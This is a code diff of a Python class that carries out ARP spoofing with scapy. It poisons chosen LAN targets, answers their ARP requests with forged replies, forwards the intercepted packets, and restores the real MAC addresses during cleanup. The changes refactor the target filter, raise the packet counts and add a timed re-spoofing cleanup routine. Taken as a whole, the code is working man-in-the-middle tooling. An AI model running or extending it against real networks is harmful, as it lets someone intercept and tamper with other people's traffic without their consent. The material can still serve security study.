@@ -30,7 +30,7 @@ class Spoofer(ActiveNetworkEntity, ABC):
         if study_time:
             self.__mapper.study_network(study_time)
         if should_scan:
-            pass # TODO: implement
+            pass  # TODO: implement
 
     def add_target(self, target_ip: IPAddress):
         logger.info(f"Adding target {target_ip} ...")
@@ -39,9 +39,12 @@ class Spoofer(ActiveNetworkEntity, ABC):
         logger.info(f"Target {target_ip} added.")
 
     @property
+    def targets_bpf(self) -> BPFFilter:
+        return " or ".join((f"host {ip}" for ip in self._targets))
+
+    @property
     def sniff_filter(self) -> BPFFilter:
-        targets_bpf = " or ".join((f"host {ip}" for ip in self._targets))
-        return f"({targets_bpf}) and ({ARP_REQUEST_BPF} or not (broadcast or multicast)) and not host {self.ip} and " \
+        return f"({self.targets_bpf}) and ({ARP_REQUEST_BPF} or not (broadcast or multicast)) and not host {self.ip} and " \
                f"not ether src {self.mac} "
 
     def _handle_sniffed_packet(self, packet: Packet):
@@ -66,7 +69,7 @@ class Spoofer(ActiveNetworkEntity, ABC):
                                                                 target_ip=target,
                                                                 spoofed_mac=self.__mapper.resolve_ip_address(
                                                                     lan_entity) if is_cleanup else None))
-        scapy.sendp(packets, iface=self.interface, count=2, verbose=False)
+        scapy.sendp(packets, iface=self.interface, count=3, verbose=False)
 
     def _pre_sniff(self):
         logger.info(f"Spoofing once targets: {self._targets}")
@@ -85,7 +88,17 @@ class Spoofer(ActiveNetworkEntity, ABC):
     def _cleanup(self):
         logger.info(f"Cleaning up spoofing of targets: {self._targets}")
         self.__spoof_once(is_cleanup=True)
+        self.__dynamic_cleanup()
         logger.info("Targets de-spoofed!")
+
+    def __dynamic_cleanup(self):
+        logger.info("Dynamic cleanup for 30 seconds")
+        scapy.sniff(
+            filter=f"({self.targets_bpf}) and {ARP_REQUEST_BPF} and not host {self.ip} and not ether src {self.mac}",
+            iface=self.interface,
+            timeout=15,
+            prn=lambda p: self.__handle_arp_requests(p, is_cleanup=True))
+        logger.info("")
 
     def __build_spoofing_packet(self, spoofed_ip: IPAddress, target_ip: IPAddress, target_mac: MACAddress = None,
                                 spoofed_mac: MACAddress = None) -> scapy.packet.Packet:
@@ -126,13 +139,16 @@ class Spoofer(ActiveNetworkEntity, ABC):
 
         scapy.sendp(forwarded_packet, iface=self.interface, verbose=False)
 
-    def __handle_arp_requests(self, recieved_packet: Packet):
+    def __handle_arp_requests(self, recieved_packet: Packet, is_cleanup=False):
         arp_layer = recieved_packet.getlayer('ARP')
         logger.warning(f"Captured arp request from {arp_layer.psrc} to {arp_layer.pdst}! Respoofing...")
-        response = self.__build_spoofing_packet(spoofed_ip=arp_layer.pdst,
-                                                target_ip=arp_layer.psrc,
-                                                target_mac=arp_layer.hwsrc)
-        scapy.sendp(response, iface=self.interface, count=10, verbose=False)
+        response = self.__build_spoofing_packet(
+            spoofed_ip=arp_layer.pdst,
+            target_ip=arp_layer.psrc,
+            target_mac=arp_layer.hwsrc,
+            spoofed_mac=self.__mapper.resolve_ip_address(arp_layer.pdst) if is_cleanup else None
+        )
+        scapy.sendp(response, iface=self.interface, count=1 if is_cleanup else 10, verbose=False)
         logger.warning(f"Respoofed {arp_layer.pdst} to {arp_layer.psrc}")
 
     @property
